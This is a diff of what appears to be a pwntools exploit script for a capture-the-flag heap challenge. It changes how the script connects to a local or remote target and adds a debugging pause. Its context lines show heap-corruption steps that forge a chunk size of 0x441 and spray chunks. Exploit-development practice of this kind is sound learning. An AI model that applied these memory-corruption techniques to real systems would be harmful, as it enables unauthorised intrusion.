@@ -13,12 +13,19 @@ cmd = '''
     continue
 '''
 
-_option = { 'run' : process(_path), 
-            'exp' : remote(add, port)}
+context.terminal = ['wt.exe', 'wsl', '-e', 'bash', '-c']
+
 def conn():
-    if(len(sys.argv) == 1):
-        return gdb.debug(_path, cmd)
-    return _option[sys.argv[1]]
+    if args.LOCAL:
+        if args.GDB:
+            p = gdb.debug(_path, cmd)
+        else:
+            p = exe.process()
+
+    elif args.REMOTE:
+        host_port = sys.argv[1:]
+        p = remote(host_port[0], int(host_port[1]))
+    return p
 
 def p(_data):
     return p64(_data, endian = 'little')
@@ -80,6 +87,7 @@ def main():
 
     #Modify current chunk's size to 0x441
     _name = _create(1)
+    pause()
     _write(_name - 0x10, p(_name - 0x10), p(0x441))
 
     #Spray chunk to make current chunk size legit
